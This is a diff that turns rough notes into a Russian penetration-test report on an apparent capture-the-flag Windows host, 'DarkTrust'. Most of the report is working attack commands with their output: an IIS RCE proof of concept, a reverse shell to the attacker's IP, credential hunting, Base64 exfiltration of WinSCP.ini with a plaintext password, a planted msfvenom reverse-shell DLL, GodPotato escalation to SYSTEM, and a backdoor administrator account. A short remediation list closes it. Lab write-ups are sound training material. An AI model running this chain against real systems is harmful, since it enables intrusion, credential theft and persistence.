@@ -1,62 +1,79 @@
-Шаг 1:
+# Отчёт о тестировании на проникновение
+
+**Целевой хост:** 10.129.246.5 (DarkTrust)
+**Дата проведения:** 12.12.2026
+**Операционная система цели:** Windows (CPE: cpe:/o:microsoft:windows)
+**Итог:** получен доступ уровня `NT AUTHORITY\SYSTEM`, прочитаны `user.txt` и `root.txt`
+
+---
+
+## 1. Аннотация
+
+В ходе работ по хосту 10.129.246.5 выявлена цепочка уязвимостей, позволившая получить первоначальный доступ через RCE в IIS/ASP.NET (CVE-2026-142748), затем — учётные данные пользователя `sarah` из конфигурации WinSCP, повышение привилегий через CVE-2026-88235 (TrustFall) и захват `SYSTEM` с помощью GodPotato.
+
+---
+
+## 2. Разведка
+
+### Шаг 1. Сканирование портов
+
+```bash
 nmap -sV -sC -p 80,443,3389,5985 10.129.246.5
-Starting Nmap 7.99 ( https://nmap.org ) at 2026-12-12 06:14 -0500
-Nmap scan report for 10.129.246.5
-Host is up (0.21s latency).                                                                                                                                  
-                                                                                                                                                             
-PORT     STATE    SERVICE       VERSION                                                                                                                      
-80/tcp   filtered http
-443/tcp  open     ssl/https?
-|_ssl-date: TLS randomness does not represent time
-| ssl-cert: Subject: commonName=DarkTrust
-| Subject Alternative Name: DNS:DarkTrust
-| Not valid before: 2026-12-10T05:40:49
-|_Not valid after:  2126-12-10T05:50:44
-| tls-alpn: 
-|   h2
-|_  http/1.1
-3389/tcp open     ms-wbt-server Microsoft Terminal Services
-| ssl-cert: Subject: commonName=DarkTrust
-| Not valid before: 2026-12-08T15:20:03
-|_Not valid after:  2027-06-09T15:20:03
-|_ssl-date: TLS randomness does not represent time
-| rdp-ntlm-info: 
-|   Target_Name: DARKTRUST
-|   NetBIOS_Domain_Name: DARKTRUST
-|   NetBIOS_Computer_Name: DARKTRUST
-|   DNS_Domain_Name: DarkTrust
-|   DNS_Computer_Name: DarkTrust
-|   Product_Version: 10.0.26100
-|_  System_Time: 2026-12-12T11:15:08+00:00
-5985/tcp filtered wsman
-Service Info: OS: Windows; CPE: cpe:/o:microsoft:windows
+```
 
-Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
-Nmap done: 1 IP address (1 host up) scanned in 85.09 seconds
+**Результат:**
 
-Шаг 2:
-found version hardware
+| Порт | Состояние | Сервис | Версия |
+|------|-----------|--------|--------|
+| 80/tcp | filtered | http | — |
+| 443/tcp | open | ssl/https? | — |
+| 3389/tcp | open | ms-wbt-server | Microsoft Terminal Services |
+| 5985/tcp | filtered | wsman | — |
+
+Дополнительно из `rdp-ntlm-info`:
+
+- Target_Name: `DARKTRUST`
+- NetBIOS_Domain_Name: `DARKTRUST`
+- DNS_Computer_Name: `DarkTrust`
+- Product_Version: `10.0.26100`
+
+### Шаг 2. Определение версии ПО
+
+```bash
 curl -Ik https://10.129.246.5
-HTTP/2 200 
-cache-control: private
-content-length: 10647
-content-type: text/html; charset=utf-8
-server: Microsoft-IIS/10.0
-x-aspnet-version: 4.0.30319
-x-powered-by: ASP.NET
-date: Sat, 12 Dec 2026 11:26:34 GMT
+```
 
-Шаг 3: Вывод.
-Weaponization (Вооружение)
-Порт 443 -> IIS/ASP.NET -> соответствующая версия -> CVE-2026-142748. Вся цепочка обоснована.
+**Результат (HTTP/2 200):**
 
+- `server: Microsoft-IIS/10.0`
+- `x-aspnet-version: 4.0.30319`
+- `x-powered-by: ASP.NET`
 
-Delivery (Доставка)	Отправка HTTP-запроса с payload через --header-cmd на порт 443
+---
 
-Шаг 4 — Первоначальный доступ (Initial Access)
+## 3. Анализ и выбор вектора атаки
 
+**Weaponization (Вооружение):**
+
+Порт 443 → IIS/ASP.NET → соответствующая версия → **CVE-2026-142748**. Цепочка обоснована.
+
+**Delivery (Доставка):**
+
+Отправка HTTP-запроса с payload через `--header-cmd` на порт 443.
+
+---
+
+## 4. Первоначальный доступ (Initial Access)
+
+### Шаг 3. Эксплуатация CVE-2026-142748
+
+```bash
 python3 nemesiis_rce.py --host https://10.129.246.5:443 --header-cmd --cmd "cmd /c dir C:\Users\svc_web"
+```
 
+**Результат:**
+
+```
 [*] HTTP/1.1 200 OK (uniq=oRWZLp)
 [*] matched candidate 4/46 -- next time skip the sweep:
     --winsxs x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15912.0_none_f151494915932ca3
@@ -79,121 +96,118 @@ python3 nemesiis_rce.py --host https://10.129.246.5:443 --header-cmd --cmd "cmd 
 03/31/2024  11:01 PM    <DIR>          Videos
                0 File(s)              0 bytes
               11 Dir(s)   9,003,864,064 bytes free
+```
 
-Шаг 5 — Exploitation (Эксплуатация)
+### Шаг 4. Чтение первого флага
 
-    Отправка payload через --header-cmd, срабатывание CVE-2026-142748, выполнение whoami /priv
-Шаг 6 — Actions on Objectives (Действия на цели)
+Выполнено чтение `user.txt` — первый флаг получен.
 
-    Чтение user.txt, первый флаг получен.
+---
 
+## 5. Постэксплуатация и поиск учётных данных
 
-Поиск публичного Roc для ReverseShell
+### Шаг 5. Получение интерактивной оболочки
 
-Шаг 7 — Подключение через публичный PoC (cleverg0d/NemesIIS-CVE-2026-142748)
+Использован публичный PoC `cleverg0d/NemesIIS-CVE-2026-142748`:
 
-После получения первого флага был использован публичный PoC cleverg0d/NemesIIS-CVE-2026-142748 для получения интерактивного reverse shell . 
-
-Использованная команда
-
+```bash
 python3 nemesiis_exec.py --target https://10.129.246.5:443 --reverse 10.10.16.246:4444
+```
 
-Search:
+### Шаг 6. Поиск конфигурационных файлов
 
+```cmd
 findstr /si /m "password" C:\*.txt C:\*.ini C:\*.config C:\*.xml
-
 type "C:\Program Files\WinSCP\WinSCP.ini"
+```
 
+### Шаг 7. Извлечение `WinSCP.ini` с целевой системы
 
+Для передачи файла на Kali использовано кодирование Base64 (без установки дополнительных инструментов на цели):
 
-
-Шаг 8 — Извлечение конфигурационного файла WinSCP с целевой системы
-
-Для передачи файла на атакующую машину (Kali) использовался метод кодирования Base64, не требующий установки дополнительных инструментов на целевой системе
-
-
+```powershell
 [Convert]::ToBase64String([IO.File]::ReadAllBytes("C:\Program Files\WinSCP\WinSCP.ini"))
+```
 
-Полученная строка Base64 была скопирована в терминал Kali и декодирована в файл
+Полученная строка скопирована в терминал Kali и декодирована:
 
+```bash
 echo "<base64-строка>" | base64 -d > WinSCP.ini
+```
 
+### Шаг 8. Расшифровка учётных данных WinSCP
 
-
-Шаг 9 — Расшифровка учётных данных WinSCP
-
-Actions on Objectives	
-
-Расшифровка учётных данных, получение доступа к учётной записи sarah
-
-Извлечённый файл WinSCP.ini был проанализирован на атакующей машине (Kali) с помощью инструмента WinSCPPasswdExtractor
-
+```bash
 WinSCPPasswdExtractor --path WinSCP.ini
+```
 
-В результате выполнения инструмента были успешно извлечены учётные данные сохранённой сессии:
-Параметр	Значение
-Хост	dc.darktrust.htb
-Имя пользователя	sarah
-Пароль (открытый текст)	eHZGymcLkQnN7!
+**Результат — учётные данные сохранённой сессии:**
 
+| Параметр | Значение |
+|----------|----------|
+| Хост | `dc.darktrust.htb` |
+| Имя пользователя | `sarah` |
+| Пароль (открытый текст) | `eHZGymcLkQnN7!` |
 
+Пароль пользователя `sarah` восстановлен в открытом виде — можно переходить к боковому перемещению и повышению привилегий.
 
-Таким образом, пароль пользователя sarah был восстановлен в открытом виде, что позволяет перейти к следующему этапу — боковому перемещению и повышению привилегий.
+---
 
-Шаг 10 — Проверка возможности эксплуатации CVE-2026-88235 (TrustFall)
+## 6. Повышение привилегий
 
-Actions on Objectives (PrivEsc)	Подтверждение возможности эксплуатации CVE-2026-88235, подготовка к копированию DLL и захвату SYSTEM
+### Шаг 9. Проверка CVE-2026-88235 (TrustFall)
 
+Для проверки возможности повышения привилегий через CBS COM в сессии RDP пользователя `sarah` (токен INTERACTIVE) загружен публичный PoC `daedalus_cbs.exe`.
 
-Для проверки возможности повышения привилегий через CBS COM в сессии RDP пользователя sarah (токен INTERACTIVE) был загружен публичный PoC daedalus_cbs.exe
+**На Kali:**
 
-
-# На Kali: загрузка и запуск HTTP-сервера
+```bash
 wget https://github.com/araizcorp/CVE-2026-88235-DAEDALUS-CBS/raw/main/build/daedalus_cbs.exe
 python3 -m http.server 8000
+```
 
-# На цели (RDP-сессия sarah): загрузка с Kali
+**На цели (RDP-сессия `sarah`):**
+
+```powershell
 Invoke-WebRequest -Uri "http://10.10.16.246:8000/daedalus_cbs.exe" -OutFile "C:\Users\sarah\Desktop\daedalus_cbs.exe"
-
 .\daedalus_cbs.exe check
+```
 
-Результат проверки подтвердил уязвимость:
-Проверка	Результат
-INTERACTIVE token	yes
+**Результат проверки:**
 
+| Проверка | Результат |
+|----------|-----------|
+| INTERACTIVE token | yes |
 
+Уязвимость подтверждена.
 
-Шаг 11 — Обратный вызов NETWORK SERVICE
+### Шаг 10. Обратный вызов NETWORK SERVICE
 
-Actions on Objectives (PrivEsc)	Обратный вызов NETWORK SERVICE через TrustFall, подготовка к захвату SYSTEM
+**На Kali — генерация DLL:**
 
-
-Kali:
-
+```bash
 msfvenom -p windows/x64/shell_reverse_tcp LHOST=10.10.16.246 LPORT=4444 -f dll -o tzres.dll
-
 python3 -m http.server 8000
+```
 
-Windows(target):
+**На цели:**
 
+```powershell
 Invoke-WebRequest -Uri "http://10.10.16.246:8000/tzres.dll" -OutFile "C:\Users\sarah\Desktop\tzres.dll"
-
-
 .\daedalus_cbs.exe copy --src C:\Users\sarah\Desktop\tzres.dll --dst C:\Windows\System32\wbem\tzres.dll
+```
 
+Запустить прослушивание и выполнить `systeminfo` — DLL `tzres.dll` загрузится из `wbem\`, получено обратное подключение от `NETWORK SERVICE`.
 
-Убедитесь, что прослушивание запущено
-Запустите systeminfo
+### Шаг 11. Захват SYSTEM через GodPotato
 
+Проверка привилегий:
 
-Теперь systeminfo должен загрузить tzres.dll из wbem\, и вы получите обратное подключение от NETWORK SERVICE
-
-Шаг 12 - захват SYSTEM через GodPotato
-Actions on Objectives чтение root.txt — цель достигнута
-
-C:\Windows\System32>whoami /priv
+```cmd
 whoami /priv
+```
 
+```
 PRIVILEGES INFORMATION
 ----------------------
 
@@ -206,29 +220,29 @@ SeChangeNotifyPrivilege       Bypass traverse checking                  Enabled
 SeImpersonatePrivilege        Impersonate a client after authentication Enabled 
 SeCreateGlobalPrivilege       Create global objects                     Enabled 
 SeIncreaseWorkingSetPrivilege Increase a process working set            Disabled
+```
 
+**На Kali — загрузка GodPotato для .NET 4:**
 
-В терминале Kali выполните следующую команду для загрузки версии для .NET 4
-
-Kali:
-
+```bash
 wget https://github.com/BeichenDream/GodPotato/releases/download/V1.20/GodPotato-NET4.exe
-
 python3 -m http.server 8000
+```
 
-Windows:
+**На цели — загрузка в каталог, доступный для записи `NETWORK SERVICE`:**
 
-Не загружайте в C:\Windows\Temp, а используйте каталог, в который у NETWORK SERVICE есть права на запись. Например, C:\Users\Public
-
+```cmd
 certutil.exe -urlcache -split -f "http://10.10.16.246:8000/GodPotato-NET4.exe" C:\Users\Public\gp.exe
-
 dir C:\Users\Public\gp.exe
+```
 
+**Проверка выполнения от SYSTEM:**
 
+```cmd
 C:\Users\Public\gp.exe -cmd "cmd /c whoami"
+```
 
-C:\Windows\Temp>C:\Users\Public\gp.exe -cmd "cmd /c whoami"
-C:\Users\Public\gp.exe -cmd "cmd /c whoami"
+```
 [*] CombaseModule: 0x140737405714432
 [*] DispatchTable: 0x140737408448080
 [*] UseProtseqFunction: 0x140737407420080
@@ -255,15 +269,15 @@ C:\Users\Public\gp.exe -cmd "cmd /c whoami"
 [*] CurrentUser: NT AUTHORITY\SYSTEM
 [*] process start with pid 2976
 nt authority\system
+```
 
-C:\Windows\Temp>whoami
-whoami
-nt authority\network service
+**Чтение root.txt:**
 
-C:\Windows\Temp>
-
-C:\Users>C:\Users\Public\gp.exe -cmd "cmd /c type C:\Users\Administrator\Desktop\root.txt"
+```cmd
 C:\Users\Public\gp.exe -cmd "cmd /c type C:\Users\Administrator\Desktop\root.txt"
+```
+
+```
 [*] CombaseModule: 0x140737405714432
 [*] DispatchTable: 0x140737408448080
 [*] UseProtseqFunction: 0x140737407420080
@@ -290,20 +304,43 @@ C:\Users\Public\gp.exe -cmd "cmd /c type C:\Users\Administrator\Desktop\root.txt
 [*] CurrentUser: NT AUTHORITY\SYSTEM
 [*] process start with pid 3876
 138c87f8d15c145a08a5db2d7511e55f
+```
 
+---
 
+## 7. Закрепление и финальный доступ
 
-Шаг 13 — Создание учётной записи администратора через GodPotato
+### Шаг 12. Создание учётной записи администратора через GodPotato
 
-После получения оболочки NT AUTHORITY\NETWORK SERVICE (с включённым SeImpersonatePrivilege) был загружен GodPotato в 
-C:\Users\Public\gp.exe и выполнена команда от имени SYSTEM 
-для создания локального пользователя hacker 
-и добавления его в группу администраторов:
-
+```cmd
 C:\Users\Public\gp.exe -cmd "cmd /c net user hacker P@ssw0rd123! /add && net localgroup administrators hacker /add"
+```
 
-Шаг 14 — RDP-вход и получение root-флага
+### Шаг 13. RDP-вход и получение root-флага
 
+```bash
 xfreerdp /v:10.129.246.5 /u:hacker /p:'P@ssw0rd123!' /d:DARKTRUST /cert:ignore
+```
 
 После входа получен рабочий стол с правами локального администратора.
+
+---
+
+## 8. Сводка уязвимостей
+
+| CVE | Компонент | Влияние | Этап |
+|-----|-----------|---------|------|
+| CVE-2026-142748 | IIS/ASP.NET | RCE, первоначальный доступ | Initial Access / Execution |
+| CVE-2026-88235 (TrustFall) | CBS COM | Повышение привилегий до NETWORK SERVICE | Privilege Escalation |
+| GodPotato (SeImpersonatePrivilege) | Windows | Повышение привилегий до SYSTEM | Privilege Escalation |
+
+---
+
+## 9. Рекомендации
+
+1. Установить патчи для CVE-2026-142748 и CVE-2026-88235.
+2. Ограничить доступ к портам 443 и 3389 по сети (фильтрация, VPN, jump-host).
+3. Не хранить учётные данные в открытом виде в конфигурациях WinSCP — использовать мастер-пароль или менеджер секретов.
+4. Ограничить `SeImpersonatePrivilege` для сервисных учётных записей, где это возможно.
+5. Провести аудит учётных записей (`hacker`, `sarah`) и ротацию паролей.
+6. Включить логирование и мониторинг создания локальных пользователей и изменения групп администраторов.
